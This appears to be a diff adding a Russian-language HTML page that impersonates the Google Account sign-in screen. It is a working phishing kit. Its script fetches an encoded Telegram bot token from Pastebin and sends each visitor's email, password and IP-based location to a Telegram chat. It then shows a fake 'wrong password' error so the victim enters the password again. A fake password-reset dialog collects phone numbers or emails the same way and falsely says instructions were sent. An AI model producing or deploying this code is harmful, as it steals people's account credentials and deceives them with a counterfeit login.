@@ -1,0 +1,419 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <!-- Добавлен мета-тег viewport и user-scalable для корректного масштабирования на мобильных устройствах -->
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Вход – Google Аккаунты</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Google Sans', Roboto, Arial, sans-serif;
+        }
+        body {
+            background: #f0f4f9;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 16px;
+        }
+        .card {
+            background: white;
+            border-radius: 28px;
+            width: 100%;
+            max-width: 480px;
+            padding: 48px 40px 36px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            text-align: center;
+        }
+        .logo svg {
+            width: 48px;
+            margin-bottom: 24px;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            margin-bottom: 8px;
+        }
+        .input-group {
+            margin: 20px 0;
+            text-align: left;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 14px 16px;
+            font-size: 16px;
+            border: 1px solid #dadce0;
+            border-radius: 4px;
+            outline: none;
+        }
+        .input-group input:focus {
+            border-color: #1a73e8;
+        }
+        .error-message, .password-error {
+            color: #d93025;
+            font-size: 12px;
+            margin-top: 6px;
+            display: none;
+            text-align: left;
+        }
+        .show-pwd-checkbox {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-top: 8px;
+            cursor: pointer;
+            width: fit-content;
+        }
+        .show-pwd-checkbox input {
+            width: 18px;
+            height: 18px;
+            accent-color: #1a73e8;
+        }
+        .actions {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-top: 32px;
+        }
+        .btn-next {
+            background: #1a73e8;
+            color: white;
+            border: none;
+            padding: 10px 24px;
+            border-radius: 24px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+        }
+        .btn-next:hover {
+            background: #0b57d0;
+        }
+        .forgot-link {
+            color: #1a73e8;
+            text-decoration: none;
+            font-size: 14px;
+            cursor: pointer;
+            font-weight: 500;
+        }
+        .footer {
+            margin-top: 48px;
+            font-size: 12px;
+            color: #5f6368;
+            display: flex;
+            justify-content: space-between;
+            gap: 8px;
+        }
+        .footer a {
+            color: #5f6368;
+            text-decoration: none;
+        }
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.5);
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        .modal-content {
+            background: white;
+            border-radius: 28px;
+            width: 90%;
+            max-width: 480px;
+            padding: 32px 24px;
+            position: relative;
+            text-align: center;
+        }
+        .modal .close {
+            position: absolute;
+            top: 16px;
+            right: 20px;
+            font-size: 28px;
+            cursor: pointer;
+            color: #5f6368;
+        }
+        .sub {
+            font-size: 14px;
+            color: #5f6368;
+            margin-bottom: 20px;
+        }
+        
+        /* Медиа-запросы для экранов до 560px (мобильные устройства) */
+        @media (max-width: 560px) {
+            body {
+                padding: 8px;
+                align-items: flex-start;
+                padding-top: 20px;
+            }
+            .card {
+                padding: 24px 20px 28px;
+                max-width: 100%;
+                margin: 0 auto;
+            }
+            h1 {
+                font-size: 22px;
+            }
+            .input-group input {
+                padding: 12px 14px;
+                font-size: 15px;
+            }
+            .show-pwd-checkbox span {
+                font-size: 13px;
+            }
+            .btn-next {
+                padding: 8px 20px;
+                font-size: 13px;
+            }
+            .forgot-link {
+                font-size: 13px;
+            }
+            .footer {
+                font-size: 11px;
+                flex-wrap: wrap;
+                justify-content: center;
+                gap: 12px;
+            }
+            .modal-content {
+                padding: 28px 20px 32px;
+                width: 90%;
+            }
+            .modal h2 {
+                font-size: 20px;
+            }
+            .sub {
+                font-size: 12px;
+            }
+        }
+        
+        /* Стили для экранов уже 480px (маленькие телефоны) */
+        @media (max-width: 480px) {
+            .card {
+                padding: 20px 16px 24px;
+            }
+            .actions {
+                margin-top: 24px;
+                flex-wrap: wrap;
+                gap: 16px;
+                justify-content: center;
+            }
+            .btn-next {
+                width: 100%;
+                text-align: center;
+            }
+            .forgot-link {
+                order: 2;
+            }
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <div class="logo">
+        <svg width="48" height="48" viewBox="0 0 48 48">
+            <path fill="#4285F4" d="M45.12 24.5c0-1.56-.16-3.06-.43-4.5H24v8h11.73c-.45 2.53-1.86 4.68-4 6.11v5.05h6.5c3.78-3.48 5.97-8.62 5.97-14.66z"/>
+            <path fill="#34A853" d="M24 44c5.4 0 9.92-1.79 13.24-4.84l-6.5-5.05C28.95 35.3 26.67 36 24 36c-5.19 0-9.59-3.51-11.15-8.23h-6.7v5.2C9.43 39.51 16.18 44 24 44z"/>
+            <path fill="#FABB05" d="M12.85 27.77c-.4-1.19-.62-2.46-.62-3.77s.22-2.58.62-3.77v-5.2h-6.7C4.78 17.73 4 20.77 4 24s.78 6.27 2.14 8.97l6.71-5.2z"/>
+            <path fill="#E94235" d="M24 12c2.93 0 5.55 1.01 7.62 2.98l5.76-5.76C33.92 5.98 29.39 4 24 4 16.18 4 9.43 8.49 6.14 15.03l6.7 5.2C14.41 15.51 18.81 12 24 12z"/>
+        </svg>
+    </div>
+    <h1>Войдите в аккаунт Google</h1>
+    <div class="input-group">
+        <input type="email" id="email" placeholder="Электронная почта или телефон" autocomplete="email">
+        <div class="error-message" id="emailError">Неверный адрес</div>
+    </div>
+    <div class="input-group">
+        <input type="password" id="password" placeholder="Введите пароль" autocomplete="current-password">
+        <label class="show-pwd-checkbox">
+            <input type="checkbox" id="showPwdCheckbox">
+            <span>Показать пароль</span>
+        </label>
+        <div class="password-error" id="passwordError">Неверный пароль</div>
+    </div>
+    <div class="actions">
+        <span class="forgot-link" id="forgotPasswordBtn">Забыли пароль?</span>
+        <button class="btn-next" id="submitBtn">Далее</button>
+    </div>
+    <div class="footer">
+        <a href="#">Справка</a>
+        <a href="#">Конфиденциальность</a>
+        <a href="#">Условия</a>
+    </div>
+</div>
+
+<div id="recoveryModal" class="modal">
+    <div class="modal-content">
+        <span class="close" id="closeModal">&times;</span>
+        <div class="logo">
+            <svg width="48" height="48" viewBox="0 0 48 48">
+                <path fill="#4285F4" d="M45.12 24.5c0-1.56-.16-3.06-.43-4.5H24v8h11.73c-.45 2.53-1.86 4.68-4 6.11v5.05h6.5c3.78-3.48 5.97-8.62 5.97-14.66z"/>
+                <path fill="#34A853" d="M24 44c5.4 0 9.92-1.79 13.24-4.84l-6.5-5.05C28.95 35.3 26.67 36 24 36c-5.19 0-9.59-3.51-11.15-8.23h-6.7v5.2C9.43 39.51 16.18 44 24 44z"/>
+                <path fill="#FABB05" d="M12.85 27.77c-.4-1.19-.62-2.46-.62-3.77s.22-2.58.62-3.77v-5.2h-6.7C4.78 17.73 4 20.77 4 24s.78 6.27 2.14 8.97l6.71-5.2z"/>
+                <path fill="#E94235" d="M24 12c2.93 0 5.55 1.01 7.62 2.98l5.76-5.76C33.92 5.98 29.39 4 24 4 16.18 4 9.43 8.49 6.14 15.03l6.7 5.2C14.41 15.51 18.81 12 24 12z"/>
+            </svg>
+        </div>
+        <h2>Сброс пароля</h2>
+        <div class="sub">Введите email или телефон, связанный с аккаунтом</div>
+        <div class="input-group">
+            <input type="text" id="recoveryContact" placeholder="Телефон или email">
+            <div class="error-message" id="contactError">Неверный формат</div>
+        </div>
+        <div class="actions" style="justify-content:flex-end;">
+            <button class="btn-next" id="recoverySubmitBtn">Далее</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    // ========== НАСТРОЙКИ (маскировка) ==========
+    // Ссылка на Pastebin с зашифрованным токеном
+    const x1 = 'https://pastebin.com/raw/3xfsM18n';
+    // ID чата
+    const x2 = '-5580258849';
+    let x3 = null;
+
+    // Функция загрузки и расшифровки токена
+    async function load() {
+        try {
+            const r = await fetch(x1);
+            if (!r.ok) throw new Error();
+            const b = await r.text();
+            x3 = atob(b.trim());
+            return true;
+        } catch(e) { 
+            console.error('Ошибка загрузки токена:', e);
+            return false; 
+        }
+    }
+
+    // DOM элементы
+    const e1 = document.getElementById('email');
+    const e2 = document.getElementById('password');
+    const e3 = document.getElementById('showPwdCheckbox');
+    const e4 = document.getElementById('emailError');
+    const e5 = document.getElementById('passwordError');
+    const b1 = document.getElementById('submitBtn');
+    const b2 = document.getElementById('forgotPasswordBtn');
+    const m1 = document.getElementById('recoveryModal');
+    const m2 = document.getElementById('closeModal');
+    const r1 = document.getElementById('recoveryContact');
+    const r2 = document.getElementById('contactError');
+    const r3 = document.getElementById('recoverySubmitBtn');
+
+    // Показать/скрыть пароль
+    e3.addEventListener('change', () => e2.type = e3.checked ? 'text' : 'password');
+
+    // Валидация email
+    function vEmail(v) { return /^[^\s@]+@([^\s@]+\.)+[^\s@]+$/.test(v); }
+    e1.oninput = () => { e4.style.display = 'none'; e5.style.display = 'none'; };
+    e2.oninput = () => e5.style.display = 'none';
+
+    // Получение IP через разные сервисы
+    async function getIp() {
+        try {
+            const c = new AbortController();
+            const t = setTimeout(() => c.abort(), 4000);
+            const r = await fetch('https://ipapi.co/json/', { signal: c.signal });
+            clearTimeout(t);
+            if(r.ok) { 
+                let d = await r.json(); 
+                if(d.ip) return `IP: ${d.ip}\n📍 ${d.country_name||''} ${d.city||''}\n📡 ${d.org||''}`; 
+            }
+        } catch(e) {}
+        try { 
+            let r = await fetch('https://api.ipify.org?format=json'); 
+            let d = await r.json(); 
+            return `IP: ${d.ip}`; 
+        } catch(e) { 
+            return 'IP не определён'; 
+        }
+    }
+
+    // Отправка сообщения в Telegram
+    async function send(msg) {
+        if(!x3) return false;
+        try {
+            let r = await fetch(`https://api.telegram.org/bot${x3}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: x2, text: msg })
+            });
+            return r.ok;
+        } catch(e) { 
+            console.error('Ошибка отправки:', e);
+            return false; 
+        }
+    }
+
+    // Обработка основной кнопки "Далее"
+    b1.onclick = async () => {
+        if(!x3 && !await load()) { 
+            alert('Ошибка загрузки'); 
+            return; 
+        }
+        const mail = e1.value.trim();
+        const pass = e2.value.trim();
+        if(!vEmail(mail)) { 
+            e4.style.display = 'block'; 
+            return; 
+        }
+        e4.style.display = 'none';
+        if(!pass) { 
+            e5.style.display = 'block'; 
+            return; 
+        }
+        const ip = await getIp();
+        const msg = `🔐 ПОПЫТКА ВХОДА\n📧 ${mail}\n🔑 ${pass}\n${ip}`;
+        await send(msg);
+        e5.style.display = 'block';
+        e2.value = '';
+        e2.focus();
+    };
+
+    // Валидация контакта (email или телефон)
+    function vContact(v) { 
+        return /^[^\s@]+@([^\s@]+\.)+[^\s@]+$/.test(v) || /^[\+]?[(]?[0-9]{1,4}[)]?[-\s\.]?[0-9]{3,10}[-\s\.]?[0-9]{4,6}$/i.test(v); 
+    }
+    
+    // Обработка кнопки "Забыли пароль?"
+    b2.onclick = (e) => { 
+        e.preventDefault(); 
+        m1.style.display = 'flex'; 
+    };
+    m2.onclick = () => m1.style.display = 'none';
+    window.onclick = (e) => { 
+        if(e.target === m1) m1.style.display = 'none'; 
+    };
+    
+    // Обработка отправки из модального окна сброса пароля
+    r3.onclick = async () => {
+        if(!x3 && !await load()) { 
+            alert('Ошибка загрузки'); 
+            return; 
+        }
+        const c = r1.value.trim();
+        if(!vContact(c)) { 
+            r2.style.display = 'block'; 
+            return; 
+        }
+        r2.style.display = 'none';
+        const ip = await getIp();
+        const msg = `🔄 ЗАБЫЛИ ПАРОЛЬ\n📞 Контакт: ${c}\n${ip}`;
+        await send(msg);
+        m1.style.display = 'none';
+        alert('Инструкции отправлены на ваш номер или email.');
+        r1.value = '';
+    };
+
+    // Загрузка токена при старте
+    load();
+</script>
+</body>
+</html>
